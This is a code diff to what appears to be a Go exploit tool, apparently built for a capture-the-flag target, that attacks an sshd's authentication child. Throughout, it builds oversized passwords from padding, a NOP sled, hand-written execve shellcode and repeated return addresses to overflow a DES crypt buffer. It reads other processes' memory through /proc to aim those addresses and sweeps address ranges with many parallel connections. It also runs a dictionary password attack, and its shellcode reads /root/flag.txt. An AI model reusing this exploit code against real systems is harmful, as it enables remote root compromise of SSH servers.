+ 				// A readable session child only exists while one of the held
+ 				// probe connections is up, so keep asking rather than giving
+ 				// up the pass when a single 90 s window finds none.
+ 				for !resolve() {
+ 				}
+					n := atomic.AddInt64(&cursor, 1) - 1
+					if n >= total {
+						return
+					}
+					addr := heapLo + n*stride
+					if aimtop {
+						addr = heapHi - (n+1)*stride
+					}
+					body := bodyAt(addr)
+					atomic.AddInt64(&conns, 1)
+					cfg := &ssh.ClientConfig{
+						User:            user,
+						HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error { return nil },
+						Timeout:         20 * time.Second,
+						Auth: []ssh.AuthMethod{
+							// The pod's sshd offers password; a plain sshd
+							// build may only offer keyboard-interactive.
+							// Offering both costs nothing: the server
+							// accepts the first one it supports.
+							ssh.Password(body),
+							ssh.KeyboardInteractive(func(_, _ string, _ []string, _ []bool) ([]string, error) {
+								return []string{body}, nil
+							}),
+						},
+					}
+					// A reset is often just a random early drop under
+					// MaxStartups rather than the crash the candidate is
+					// meant to cause, so the same address is tried a few
+					// times before the cursor moves on.
+					var c *ssh.Client
+					var err error
+					verdict := "ok"
+					for attempt := 0; attempt < 3; attempt++ {
+						c, err = ssh.Dial("tcp", host, cfg)
+						if err == nil {
+							break
+						}
+						verdict = classify(err)
+						if verdict != "reset (crash?)" && verdict != "eof" {
+							break
+						}
+						if attempt < 2 {
+							time.Sleep(time.Duration(delayMs+20) * time.Millisecond)
+						}
+					}
+					if err == nil {
+						s, e := c.NewSession()
+						if e != nil {
+							verdict = "session:" + e.Error()
+						} else {
+							out, _ := s.CombinedOutput(shellcmd)
+							verdict = "shell:" + string(out)
+							s.Close()
+						}
+						c.Close()
+					}
+					cmap.Store(verdict, true)
+					fmt.Printf("heapaim conn n=%d conns=%d verdict=%s\n",
+						n, atomic.LoadInt64(&conns), verdict)
+					if verdict == "ok" || strings.HasPrefix(verdict, "session:") || strings.HasPrefix(verdict, "shell:") {
+						mark("heapaim LOGGED IN n=%d %s", n, verdict)
+						return
+					}
+				}
+			}()
+		}
+		wg.Wait()
+		var cs []string
+		cmap.Range(func(k, v any) bool {
+			cs = append(cs, fmt.Sprintf("%v=%v", k, v))
+			return true
+		})
+		fmt.Printf("heapaim done n=%d conns=%d %v\n", atomic.LoadInt64(&cursor), atomic.LoadInt64(&conns), cs)
+
+	case "ownscan":
+		// Census mode: what does a login actually leave behind? Dial as
+		// -probeuser and as -user with the same long body the sweep sends, keep
+		// both connections open, then list every sshd child with its owner,
+		// whether webapp can read its maps, and whether the marker the leak
+		// scan searches for is present in its memory. This is the measurement
+		// that decides whether the region model in heapaim can ever resolve.
+		payload := buildPayload(cmd3)
+		marker := []byte("\x01\x02SANTAMARKER12345678")
+		sled := bytes.Repeat([]byte{0x90}, sledn)
+		tail := (probelen - padn - sledn - len(payload)) &^ 7
+		if tail < 8 {
+			fmt.Printf("ownscan: padn=%d sledn=%d payload=%d leaves tail %d\n", padn, sledn, len(payload), tail)
+			return
+		}
+		var bodyb []byte
+		bodyb = append(bodyb, marker...)
+		bodyb = append(bodyb, bytes.Repeat([]byte{'X'}, padn)...)
+		bodyb = append(bodyb, sled...)
+		bodyb = append(bodyb, payload...)
+		for i := 0; i < tail/8; i++ {
+			bodyb = append(bodyb, 'Z', 'Z', 'Z', 'Z', 'Z', 'Z', 'Z', 'Z')
+		}
+		body := string(bodyb)
+		dialOne := func(who string) (*ssh.Client, error) {
+			cfg := &ssh.ClientConfig{
+				User:            who,
+				HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error { return nil },
+				Timeout:         20 * time.Second,
+				Auth: []ssh.AuthMethod{
+					ssh.Password(body),
+					ssh.KeyboardInteractive(func(_, _ string, qs []string, _ []bool) ([]string, error) {
+						r := make([]string, len(qs))
+						for i := range r {
+							r[i] = body
+						}
+						return r, nil
+					}),
+				},
+			}
+			return ssh.Dial("tcp", host, cfg)
+		}
+		nconn := workers
+		if nconn < 1 {
+			nconn = 1
+		}
+		var kept []*ssh.Client
+		for _, who := range []string{probeuser, user} {
+			okc, badc := 0, 0
+			var lastErr error
+			for i := 0; i < nconn; i++ {
+				c, e := dialOne(who)
+				if e != nil {
+					badc++
+					lastErr = e
+					continue
+				}
+				okc++
+				kept = append(kept, c)
+			}
+			fmt.Printf("ownscan dial user=%s ok=%d fail=%d body=%d err=%v\n", who, okc, badc, len(body), lastErr)
+		}
+		scanOnce := func(tag string) {
+			ds, e := os.ReadDir("/proc")
+			if e != nil {
+				fmt.Printf("ownscan %s readdir: %v\n", tag, e)
+				return
+			}
+			for _, d := range ds {
+				name := d.Name()
+				if len(name) == 0 || name[0] < '0' || name[0] > '9' {
+					continue
+				}
+				cb, e := os.ReadFile("/proc/" + name + "/comm")
+				if e != nil || !strings.Contains(string(cb), "sshd") {
+					continue
+				}
+				sb, _ := os.ReadFile("/proc/" + name + "/status")
+				uid := "?"
+				for _, ln := range strings.Split(string(sb), "\n") {
+					if strings.HasPrefix(ln, "Uid:") {
+						uid = strings.TrimSpace(strings.TrimPrefix(ln, "Uid:"))
+					}
+				}
+				maps, me := os.ReadFile("/proc/" + name + "/maps")
+				if me != nil {
+					fmt.Printf("ownscan %s pid=%s comm=%s uid=%s nomaps %v\n", tag, name, strings.TrimSpace(string(cb)), uid, me)
+					continue
+				}
+				// One readable child is the whole point: find the marker in it.
+				hit, hitRegion := -1, ""
+				for _, ln := range strings.Split(string(maps), "\n") {
+					f := strings.Fields(ln)
+					if len(f) < 2 || !strings.Contains(f[1], "w") {
+						continue
+					}
+					lo, hi := int64(0), int64(0)
+					fmt.Sscanf(f[0], "%x-%x", &lo, &hi)
+					if hi <= lo || hi-lo > 32<<20 {
+						continue
+					}
+					fm, e := os.Open("/proc/" + name + "/mem")
+					if e != nil {
+						continue
+					}
+					buf := make([]byte, hi-lo)
+					n, e := fm.ReadAt(buf, lo)
+					fm.Close()
+					if e != nil && n < len(marker) {
+						continue
+					}
+					if k := bytes.Index(buf[:n], marker); k >= 0 {
+						hit = int(lo) + k
+						hitRegion = fmt.Sprintf("%s len=%d", f[0], n)
+						break
+					}
+				}
+				fmt.Printf("ownscan %s pid=%s comm=%s uid=%s maps=%dbytes marker=%s %s\n",
+					tag, name, strings.TrimSpace(string(cb)), uid, len(maps),
+					func() string {
+						if hit < 0 {
+							return "absent"
+						}
+						return fmt.Sprintf("@0x%x", hit)
+					}(), hitRegion)
+			}
+		}
+		scanOnce("immediate")
+		hold := 60
+		if n, e := strconv.Atoi(pass); e == nil && n > 0 {
+			hold = n
+		}
+		fmt.Printf("ownscan holding %d connections for %ds\n", len(kept), hold)
+		for t := 0; t < hold; t += 5 {
+			time.Sleep(5 * time.Second)
+			scanOnce(fmt.Sprintf("t+%d", t+5))
+		}
+		for _, c := range kept {
+			c.Close()
+		}
+		fmt.Println("ownscan done")
+	case "perconn":
+		// One candidate per connection, and the region the candidate is read
+		// out of comes from the maps of the child that will actually receive
+		// that password. The worker dials the socket first, which makes sshd
+		// fork its sshd-session/sshd-auth children, then does the KEX, then
+		// claims the newest unclaimed child of the name we care about and
+		// reads /proc/<pid>/maps: the stack and the mmap'd chunk are randomised
+		// per connection, so an address taken from any other child only matches
+		// a small share of connections.
+		payload := buildPayload(cmd3)
+		marker := []byte("\x01\x02SANTAMARKER12345678")
+		sled := bytes.Repeat([]byte{0x90}, sledn)
+		stride := int64(sledn)
+		if sweepStride > 0 {
+			stride = sweepStride
+		}
+		if stride < 8 {
+			stride = 8
+		}
+		tail := (pwlen - padn - sledn - len(payload)) &^ 7
+		if tail < 8 {
+			fmt.Printf("perconn: padn=%d sledn=%d payload=%d leaves tail %d, want at least 8\n",
+				padn, sledn, len(payload), tail)
+			return
+		}
+		bodyAt := func(addr int64) string {
+			var b []byte
+			b = append(b, bytes.Repeat([]byte{'X'}, padn)...)
+			b = append(b, sled...)
+			b = append(b, payload...)
+			for i := 0; i < tail/8; i++ {
+				b = append(b, byte(addr), byte(addr>>8), byte(addr>>16), byte(addr>>24),
+					byte(addr>>32), byte(addr>>40), byte(addr>>48), byte(addr>>56))
+			}
+			return string(append(marker, b...))
+		}
+		var cursor int64
+		var conns int64
+		limitBytes := int64(fill)
+		if limitBytes <= 0 {
+			limitBytes = 1 << 20
+		}
+		total := limitBytes / stride
+		var claimed sync.Map
+		var cmap sync.Map
+		mark := func(format string, args ...any) {
+			line := fmt.Sprintf(format, args...)
+			fmt.Println(line)
+			for _, p := range []string{"/tmp/perconn.txt", "/app/data/perconn.txt"} {
+				if f, e := os.OpenFile(p, os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0o666); e == nil {
+					fmt.Fprintln(f, line)
+					f.Close()
+				}
+			}
+		}
+		go func() {
+			for {
+				time.Sleep(5 * time.Second)
+				n := atomic.LoadInt64(&cursor)
+				var cs []string
+				cmap.Range(func(k, v any) bool {
+					cs = append(cs, fmt.Sprintf("%v=%v", k, v))
+					return true
+				})
+				fmt.Printf("perconn progress n=%d/%d conns=%d %v\n",
+					n, total, atomic.LoadInt64(&conns), cs)
+				if n >= total {
+					return
+				}
+			}
+		}()
+		// claimChild waits for the child this connection just caused sshd to
+		// fork. It matches on /proc/<pid>/comm so the tool's own processes, whose
+		// command line also contains the child name, do not masquerade as
+		// children, and it prefers sshd-auth (the process that runs crypt(3))
+		// over sshd-session and the listener.
+		lastGood := 0
+		self := os.Getpid()
+		// The children re-exec with a process title like
+		// "sshd: /usr/local/sbin/sshd [auth]" while comm stays "sshd", so the
+		// name has to be tried as comm, as the bare title token and as the
+		// bracketed form.
+		wants := []string{"[auth]", childname, "sshd-auth", "[priv]", "sshd"}
+		claimChild := func() int {
+			for _, want := range wants {
+				// A fresh deadline per name: the auth child's title carries
+				// "[auth]", not the -childname spelling, so every variant has
+				// to get its own wait for the fork.
+				deadline := time.Now().Add(300 * time.Millisecond)
+				for time.Now().Before(deadline) {
+					for _, pid := range sshdAuthPids(want) {
+						if pid == self {
+							continue
+						}
+						if _, dup := claimed.LoadOrStore(pid, true); dup {
+							continue
+						}
+						lastGood = pid
+						return pid
+					}
+					if want != wants[0] {
+						break
+					}
+					time.Sleep(2 * time.Millisecond)
+				}
+			}
+			return lastGood
+		}
+		releaseChild := func(pid int) {
+			if pid > 0 {
+				claimed.Delete(pid)
+			}
+		}
+		// regionOf picks the same region index in this child that -regionN,
+		// -regfromtop or -regsize names, using the ordering heapaim uses.
+		regionOf := func(pid int) (int64, int64, int, bool) {
+			mp, err := os.ReadFile(fmt.Sprintf("/proc/%d/maps", pid))
+			if err != nil {
+				return 0, 0, 0, false
+			}
+			var regs []int64
+			var heapRng [2]int64
+			var others [][2]int64
+			for _, l := range strings.Split(string(mp), "\n") {
+				f := strings.Fields(l)
+				if len(f) < 2 || !strings.HasPrefix(f[1], "rw-p") {
+					continue
+				}
+				rg := strings.SplitN(f[0], "-", 2)
+				lo, _ := strconv.ParseInt(rg[0], 16, 64)
+				hi, _ := strconv.ParseInt(rg[1], 16, 64)
+				if hi <= lo || hi-lo > 64<<20 {
+					continue
+				}
+				if strings.HasSuffix(l, "[heap]") {
+					heapRng = [2]int64{lo, hi}
+					continue
+				}
+				others = append(others, [2]int64{lo, hi})
+			}
+			if heapRng[1] > 0 {
+				regs = append(regs, heapRng[0], heapRng[1])
+			}
+			for _, o := range others {
+				regs = append(regs, o[0], o[1])
+			}
+			n := regionN
+			if regfromtop >= 0 {
+				n = len(regs)/2 - 1 - regfromtop
+			}
+			if regsize >= 0 {
+				n = -1
+				for r := 0; r+1 < len(regs); r += 2 {
+					if regs[r+1]-regs[r] == regsize {
+						n = r / 2
+					}
+				}
+			}
+			if n < 0 || 2*n+1 >= len(regs) {
+				return 0, 0, n, false
+			}
+			return regs[2*n], regs[2*n+1], n, true
+		}
+		var wg sync.WaitGroup
+		for w := 0; w < workers; w++ {
+			wg.Add(1)
+			go func() {
+				defer wg.Done()
+				for atomic.LoadInt64(&cursor) < total {
+					n := atomic.AddInt64(&cursor, 1) - 1
+					if n >= total {
+						return
+					}
+					// The first attempt is short and never crashes, so it makes
+					// sshd fork the auth child; the second is keyboard-interactive,
+					// whose callback runs when the request is about to go out on
+					// that same child. It claims the child, reads its maps and
+					// aims the body inside the region this connection owns.
+					var pid, rn int
+					var lo, hi, addr int64
+					var nc net.Conn
+					var e error
+					// claimFor returns the child serving *this* connection: the
+					// child inherits the accepted socket, so its fd table holds
+					// the same socket inode that /proc/net/tcp lists for our
+					// local port. Without that the aim would use another
+					// connection's randomised layout and miss.
+					claimFor := func() int {
+						port := 0
+						if nc != nil {
+							if ta, ok := nc.LocalAddr().(*net.TCPAddr); ok {
+								port = ta.Port
+							}
+						}
+						for _, w := range wants {
+							if p := childForPort(port, w); p > 0 {
+								return p
+							}
+						}
+						return claimChild()
+					}
+					ask := func(_, _ string, qs []string, _ []bool) ([]string, error) {
+						pid = claimFor()
+						var ok bool
+						lo, hi, rn, ok = regionOf(pid)
+						if !ok {
+							return []string{"short"}, nil
+						}
+						addr = lo + n*stride
+						if aimtop {
+							addr = hi - (n+1)*stride
+						}
+						body := bodyAt(addr)
+						ans := make([]string, len(qs))
+						for i := range ans {
+							ans[i] = body
+						}
+						return ans, nil
+					}
+					conf := &ssh.ClientConfig{
+						User:            user,
+						HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error { return nil },
+						Timeout:         20 * time.Second,
+						Auth: []ssh.AuthMethod{
+							ssh.Password("short"),
+							ssh.KeyboardInteractive(ask),
+						},
+					}
+					atomic.AddInt64(&conns, 1)
+					nc, e = net.DialTimeout("tcp", host, 20*time.Second)
+					verdict := "ok"
+					if e != nil {
+						verdict = "dial:" + e.Error()
+					}
+					var cc ssh.Conn
+					var chans <-chan ssh.NewChannel
+					var reqs <-chan *ssh.Request
+					if e == nil {
+						cc, chans, reqs, e = ssh.NewClientConn(nc, host, conf)
+					}
+					if e == nil {
+						cl := ssh.NewClient(cc, chans, reqs)
+						s, se := cl.NewSession()
+						if se != nil {
+							verdict = "session:" + se.Error()
+						} else {
+							out, _ := s.CombinedOutput(shellcmd)
+							verdict = "shell:" + string(out)
+							s.Close()
+						}
+						cl.Close()
+					} else {
+						verdict = classify(e)
+					}
+					if nc != nil {
+						nc.Close()
+					}
+					releaseChild(pid)
+					cmap.Store(verdict, true)
+					fmt.Printf("perconn conn n=%d pid=%d region=%d %#x..%#x addr=%#x verdict=%s\n",
+						n, pid, rn, lo, hi, addr, verdict)
+					if verdict == "ok" || strings.HasPrefix(verdict, "session:") ||
+						strings.HasPrefix(verdict, "shell:") {
+						mark("perconn LOGGED IN n=%d pid=%d addr=%#x %s", n, pid, addr, verdict)
+						return
+					}
+				}
+			}()
+		}
+		wg.Wait()
+		var cs []string
+		cmap.Range(func(k, v any) bool {
+			cs = append(cs, fmt.Sprintf("%v=%v", k, v))
+			return true
+		})
+		fmt.Printf("perconn done n=%d conns=%d %v\n", atomic.LoadInt64(&cursor), atomic.LoadInt64(&conns), cs)
+
+	case "dict":
+
+		// File-driven dictionary against the pod's own sshd, which runs its
+		// auth child as root: -dictfile holds one candidate per line and the
+		// first that logs in is written to -winfile. sshd-auth dies on the
+		// candidate that overflows the DES key buffer, so the child that
+		// serves a candidate is not the child that served the previous one.
+		data, err := os.ReadFile(dictfile)
+		if err != nil {
+			fmt.Println("dictfile:", err)
+			return
+		}
+		seen := map[string]bool{}
+		for i, cand := range strings.Split(string(data), "\n") {
+			cand = strings.TrimSpace(cand)
+			if cand == "" || seen[cand] {
+				continue
+			}
+			// musl's DES crypt only reads the first 8 bytes of the password.
+			key := cand
+			if len(key) > 8 {
+				key = key[:8]
+			}
+			if seen[key] {
+				continue
+			}
+			seen[key] = true
+			out := attempt(host, user, cand, auth)
+			if i%50 == 0 {
+				fmt.Printf("%d %-24s %s\n", i, cand, out)
+			}
+			if out == "logind" {
+				fmt.Printf("WINNER %s\n", cand)
+				os.WriteFile(winfile, []byte(cand+"\n"), 0644)
+				return
+			}
+		}
+		fmt.Println("dict exhausted")
 	case "pwlist":
 		// Busybox sshd serves auth in the listener, so a wrong password
 		// costs one connection and nothing else. -payload holds candidates
@@ -1044,6 +2470,58 @@ func main() {
 		close(stop)
 		time.Sleep(80 * time.Millisecond)
 		dumpAuthChildren(seen)
+	case "spwatch":
+		// Hold one connection open and read the child serving it: the syscall
+		// line gives the stack pointer of the process blocked in poll/read, and
+		// the maps give the region that contains it. That pins the window the
+		// DES frame sits in without needing /proc/<pid>/mem. The scan runs in a
+		// ticker goroutine because the pod's sshd picks password before
+		// keyboard-interactive, so the callback alone would never fire.
+		stop := make(chan struct{})
+		go func() {
+			t := time.NewTicker(150 * time.Millisecond)
+			defer t.Stop()
+			for {
+				select {
+				case <-t.C:
+					scanForSp(childname, pass)
+				case <-stop:
+					return
+				}
+			}
+		}()
+		kbd := ssh.KeyboardInteractive(func(_, _ string, qs []string, _ []bool) ([]string, error) {
+			scanForSp(childname, pass)
+			time.Sleep(time.Duration(delayMs) * time.Millisecond)
+			r := make([]string, len(qs))
+			for i := range r {
+				r[i] = pass
+			}
+			return r, nil
+		})
+		cfg := &ssh.ClientConfig{
+			User:            user,
+			Auth:            []ssh.AuthMethod{ssh.Password(pass), kbd},
+			HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error { return nil },
+			Timeout:         30 * time.Second,
+		}
+		c, err := ssh.Dial("tcp", host, cfg)
+		if err != nil {
+			fmt.Println("spwatch:", classify(err), firstLine(err.Error()))
+		} else {
+			// A short command keeps this connection's child alive, so the
+			// ticker sees the process that served the authentication and its
+			// stack still holds the DES frame's remains.
+			fmt.Println("spwatch: logged in")
+			if s, e := c.NewSession(); e == nil {
+				s.CombinedOutput("sleep 2")
+				s.Close()
+			}
+			c.Close()
+		}
+		close(stop)
+		time.Sleep(200 * time.Millisecond)
+		scanForSp(childname, pass)
 	case "bases":
 		// Sample how much the PIE base and the stack of a freshly exec'd
 		// sshd-auth vary. Our own copy runs as webapp, so its maps are
@@ -1155,7 +2633,7 @@ func main() {
 			}
 			out := attempt(host, u, p, auth)
 			if out != "reset (crash?)" && out != "eof" {
-				fmt.Printf("known HIT off=%#d addr=%#x -> %s\n", off, v, out)
+				fmt.Printf("known HIT off=%d addr=%#x -> %s\n", off, v, out)
 			}
 		}
 		fmt.Printf("known swept %#x..%#x step %d from top %#x\n", from, to, step, top)
@@ -1597,8 +3075,12 @@ func main() {
 		addLea(offC)
 		offSh := addStr("/bin/sh")
 		addLea(offSh)
-		sc = append(sc, 0x48, 0x89, 0xe7) // mov rdi,rsp
-		sc = append(sc, 0x48, 0x89, 0xe6) // mov rsi,rsp
+		sc = append(sc, 0x48, 0x89, 0xe6) // mov rsi,rsp (argv)
+		// execve's first argument is the path *string*, not the argv array: rdi
+		// has to point at "/bin/sh" itself, not at argv[0]. Verified locally
+		// with tools/go/sctest, which maps the body and jumps into it.
+		sc = append(sc, 0x48, 0x8d, 0x3d, 0, 0, 0, 0) // lea rdi,[rip+offSh]
+		leas = append(leas, lea{at: len(sc) - 4, off: offSh})
 		sc = append(sc, 0x48, 0x31, 0xd2) // xor rdx,rdx
 		sc = append(sc, 0x48, 0xc7, 0xc0, 0x3b, 0x00, 0x00, 0x00)
 		sc = append(sc, 0x0f, 0x05) // syscall
@@ -1617,16 +3099,10 @@ func main() {
 			return
 		}
 		body := append(bytes.Repeat([]byte{0x90}, sled-len(payload)), payload...)
-		cfg := &ssh.ClientConfig{
-			User: user,
-			Auth: make([]ssh.AuthMethod, 0, 1),
-			HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error {
-				return nil
-			},
-			Timeout: 20 * time.Second,
-		}
 		a := afrom
 		conns := 0
+		hist := map[string]int{}
+		survivors := []string{}
 		// A hit shows up in two ways: the execed shell leaves the connection
 		// open (Dial times out) or the shell exits and the link closes cleanly.
 		// Log lines go to several directories because the pod wipes them
@@ -1641,33 +3117,608 @@ func main() {
 				}
 			}
 		}
+		// One candidate costs a full TCP plus key-exchange handshake, so the
+		// sweep is handshake-bound rather than CPU-bound. -workers runs that
+		// many dials at once, which is what makes the 2 GiB window finish in
+		// minutes instead of hours.
+		type result struct {
+			addr    int64
+			verdict string
+		}
+		jobs := make(chan int64, workers*4)
+		done := make(chan []result, workers)
+		var wg sync.WaitGroup
+		for w := 0; w < workers; w++ {
+			wg.Add(1)
+			go func() {
+				defer wg.Done()
+				var got []result
+				cfg := &ssh.ClientConfig{
+					User:            user,
+					HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error { return nil },
+					Timeout:         20 * time.Second,
+				}
+				for addr := range jobs {
+					var q [8]byte
+					for i := 0; i < 8; i++ {
+						q[i] = byte(uint64(addr) >> (8 * i))
+					}
+					cfg.Auth = []ssh.AuthMethod{ssh.Password(string(body) + string(q[:]))}
+					c, err := ssh.Dial("tcp", host, cfg)
+					verdict := "ok"
+					if err != nil {
+						verdict = err.Error()
+						switch {
+						case strings.Contains(verdict, "timeout"):
+							verdict = "timeout"
+						case strings.Contains(verdict, "reset"):
+							verdict = "reset"
+						case strings.Contains(verdict, "EOF") || strings.Contains(verdict, "eof"):
+							verdict = "eof"
+						}
+					} else {
+						s, e := c.NewSession()
+						if e != nil {
+							verdict = "session:" + e.Error()
+						} else {
+							out, _ := s.CombinedOutput(shellcmd)
+							verdict = "shell:" + string(out)
+							s.Close()
+						}
+						c.Close()
+					}
+					got = append(got, result{addr, verdict})
+					// Report a survivor the moment it happens: a pass is
+					// twenty minutes long and the flag is worth reading
+					// as soon as the shell answers.
+					if verdict != "reset" && verdict != "eof" {
+						mark("sc hit %#x %s", addr, verdict)
+					}
+					if len(got)%250 == 0 {
+						fmt.Printf("sc at %#x (%d done)\n", addr, len(got))
+					}
+				}
+				done <- got
+			}()
+		}
+		go func() {
+			for a < ato {
+				jobs <- a
+				a += astep
+			}
+			close(jobs)
+		}()
+		wg.Wait()
+		close(done)
+		for got := range done {
+			for _, r := range got {
+				conns++
+				hist[r.verdict]++
+				if r.verdict != "reset" {
+					survivors = append(survivors, fmt.Sprintf("%#x:%s", r.addr, r.verdict))
+				}
+			}
+		}
+		sort.Slice(survivors, func(i, j int) bool { return survivors[i] < survivors[j] })
+		for k, v := range hist {
+			fmt.Printf("hist %s=%d\n", k, v)
+		}
+		if len(survivors) > 40 {
+			mark("sc surv %s +%d more", strings.Join(survivors[:40], ","), len(survivors)-40)
+		} else if len(survivors) > 0 {
+			mark("sc surv %s", strings.Join(survivors, ","))
+		}
+		fmt.Printf("sc swept %#x..%#x step %#x conns=%d surv=%d\n", afrom, ato, astep, conns, len(survivors))
+	case "band2":
+		// Two-stage sweep that removes the stale-band problem: the worker's
+		// stack is re-mmap'd whenever a crashed worker is replaced, so a band
+		// measured minutes ago can be wrong. Stage one probes the window
+		// coarsely with the same password body and keeps the probes that did
+		// not fault; stage two sweeps a fine grid inside each surviving probe
+		// before the stack has had a chance to move.
+		var sc []byte
+		sc = append(sc, 0x31, 0xc0, 0x50)
+		type lea struct {
+			at  int
+			off int
+		}
+		var leas []lea
+		addLea := func(off int) {
+			sc = append(sc, 0x48, 0x8d, 0x05, 0, 0, 0, 0)
+			leas = append(leas, lea{at: len(sc) - 4, off: off})
+			sc = append(sc, 0x50)
+		}
+		data := []byte{}
+		addStr := func(s string) int {
+			off := len(data)
+			data = append(data, s...)
+			data = append(data, 0)
+			return off
+		}
+		offCmd := addStr("cat /root/flag.txt > /app/data/fc.txt")
+		addLea(offCmd)
+		offC := addStr("-c")
+		addLea(offC)
+		offSh := addStr("/bin/sh")
+		addLea(offSh)
+		sc = append(sc, 0x48, 0x89, 0xe6)
+		sc = append(sc, 0x48, 0x8d, 0x3d, 0, 0, 0, 0)
+		leas = append(leas, lea{at: len(sc) - 4, off: offSh})
+		sc = append(sc, 0x48, 0x31, 0xd2)
+		sc = append(sc, 0x48, 0xc7, 0xc0, 0x3b, 0x00, 0x00, 0x00)
+		sc = append(sc, 0x0f, 0x05)
+		for _, l := range leas {
+			disp := int32(len(sc) + l.off - (l.at + 4))
+			sc[l.at] = byte(disp)
+			sc[l.at+1] = byte(disp >> 8)
+			sc[l.at+2] = byte(disp >> 16)
+			sc[l.at+3] = byte(disp >> 24)
+		}
+		payload := append(append([]byte{}, sc...), data...)
+		total := padn + fill + sledn + len(payload)
+		if fill < 8 || total > 1024 {
+			fmt.Printf("band2: padn+fill+sledn+payload = %d, needs 8..1024\n", total)
+			return
+		}
+		sled := bytes.Repeat([]byte{0x90}, sledn)
+		mark := func(format string, args ...any) {
+			line := fmt.Sprintf(format, args...)
+			fmt.Println(line)
+			for _, p := range []string{"/tmp/hits.txt", "/var/tmp/hits.txt", "/app/data/hits.txt", "/dev/shm/hits.txt", "/usr/local/share/sn/hits.txt"} {
+				if f, e := os.OpenFile(p, os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0o666); e == nil {
+					fmt.Fprintln(f, line)
+					f.Close()
+				}
+			}
+		}
+		cfg := &ssh.ClientConfig{
+			User:            user,
+			HostKeyCallback: func(string, net.Addr, ssh.PublicKey) error { return nil },
+			Timeout:         20 * time.Second,
+		}
+		dial := func(addr int64) string {
+			head := make([]byte, padn+fill)
+			for i := range head {
+				head[i] = byte(uint64(addr) >> (8 * (i % 8)))
+			}
+			body := append(append(append([]byte{}, head...), sled...), payload...)
+			cfg.Auth = []ssh.AuthMethod{ssh.Password(string(body))}
+			c, err := ssh.Dial("tcp", host, cfg)
+			if err != nil {
+				s := err.Error()
+				if strings.Contains(s, "reset") {
+					return "reset"
+				}
+				return "eof"
+			}
+			s, e := c.NewSession()
+			if e != nil {
+				c.Close()
+				return "session:" + e.Error()
+			}
+			out, _ := s.CombinedOutput(shellcmd)
+			s.Close()
+			c.Close()
+			return "shell:" + string(out)
+		}
+		// Stage one: which coarse probes survive.
+		var seeds []int64
+		var mu sync.Mutex
+		var wg sync.WaitGroup
+		jobs := make(chan int64, 512)
+		for w := 0; w < workers; w++ {
+			wg.Add(1)
+			go func() {
+				defer wg.Done()
+				for a := range jobs {
+					v := dial(a)
+					if v != "reset" {
+						mu.Lock()
+						seeds = append(seeds, a)
+						mu.Unlock()
+						if strings.HasPrefix(v, "shell:") || strings.HasPrefix(v, "session:") || v == "ok" || v == "timeout" {
+							mark("band2 hit %#x %s", a, v)
+						}
+					}
+				}
+			}()
+		}
+		go func() {
+			for a := afrom; a < ato; a += astep {
+				jobs <- a
+			}
+			close(jobs)
+		}()
+		wg.Wait()
+		sort.Slice(seeds, func(i, j int) bool { return seeds[i] < seeds[j] })
+		fmt.Printf("band2 seeds=%d %s\n", len(seeds), func() string {
+			if len(seeds) > 12 {
+				return fmt.Sprintf("%#x..%#x", seeds[0], seeds[len(seeds)-1])
+			}
+			return fmt.Sprintf("%v", seeds)
+		}())
+		// Stage two: fine grid around each seed. The stride comes from the
+		// sled, not the coarse step: any candidate inside the NOP window works.
+		var fine int64 = int64((sledn / 2) &^ 7)
+		if fine < 8 {
+			fine = 8
+		}
+		var wg2 sync.WaitGroup
+		fjobs := make(chan int64, 4096)
+		seen := map[int64]bool{}
+		for _, s := range seeds {
+			for a := s - astep / 4; a < s+astep/4; a += fine {
+				if !seen[a] {
+					seen[a] = true
+					fjobs <- a
+				}
+			}
+		}
+		close(fjobs)
+		for w := 0; w < workers; w++ {
+			wg2.Add(1)
+			go func() {
+				defer wg2.Done()
+				for a := range fjobs {
+					v := dial(a)
+					if v != "reset" && v != "eof" {
+						mark("band2 fine hit %#x %s", a, v)
+					}
+				}
+			}()
+		}
+		wg2.Wait()
+		fmt.Printf("band2 done padn=%d fill=%d sledn=%d fine=%#x seeds=%d\n", padn, fill, sledn, fine, len(seeds))
+	case "rep":
+		// The slot offset is the unknown that a plain sled sweep has to
+		// multiply the address space by. A repeating 8-byte return address
+		// removes it: musl copies the salt from offset 0 of the password, so
+		// whichever 8-aligned position holds the saved return address receives
+		// the same candidate value. Only the alignment phase (0..7) stays
+		// unknown, and that is a separate pass. The address points at the NOP
+		// sled that follows the fill, so the stride only has to be inside the
+		// sled, exactly as in sc mode.
+		var sc []byte
+		sc = append(sc, 0x31, 0xc0, 0x50) // xor eax,eax; push rax
+		type lea struct {
+			at  int
+			off int
+		}
+		var leas []lea
+		addLea := func(off int) {
+			sc = append(sc, 0x48, 0x8d, 0x05, 0, 0, 0, 0)
+			leas = append(leas, lea{at: len(sc) - 4, off: off})
+			sc = append(sc, 0x50)
+		}
+		data := []byte{}
+		addStr := func(s string) int {
+			off := len(data)
+			data = append(data, s...)
+			data = append(data, 0)
+			return off
+		}
+		offCmd := addStr("cat /root/flag.txt > /app/data/fc.txt")
+		addLea(offCmd)
+		offC := addStr("-c")
+		addLea(offC)
+		offSh := addStr("/bin/sh")
+		addLea(offSh)
+		sc = append(sc, 0x48, 0x89, 0xe6) // mov rsi,rsp
+		sc = append(sc, 0x48, 0x8d, 0x3d, 0, 0, 0, 0) // lea rdi,[rip+offSh]
+		leas = append(leas, lea{at: len(sc) - 4, off: offSh})
+		sc = append(sc, 0x48, 0x31, 0xd2) // xor rdx,rdx
+		sc = append(sc, 0x48, 0xc7, 0xc0, 0x3b, 0x00, 0x00, 0x00)
+		sc = append(sc, 0x0f, 0x05)
+		for _, l := range leas {
+			disp := int32(len(sc) + l.off - (l.at + 4))
+			sc[l.at] = byte(disp)
+			sc[l.at+1] = byte(disp >> 8)
+			sc[l.at+2] = byte(disp >> 16)
+			sc[l.at+3] = byte(disp >> 24)
+		}
+		payload := append(append([]byte{}, sc...), data...)
+		total := padn + fill + sledn + len(payload)
+		if fill < 8 || total > 1024 {
+			fmt.Printf("rep: padn+fill+sledn+payload = %d, needs 8..1024\n", total)
+			return
+		}
+		sled := bytes.Repeat([]byte{0x90}, sledn)
+		fmt.Printf("rep payload=%x len=%d\n", payload, len(payload))
+		mark := func(format string, args ...any) {
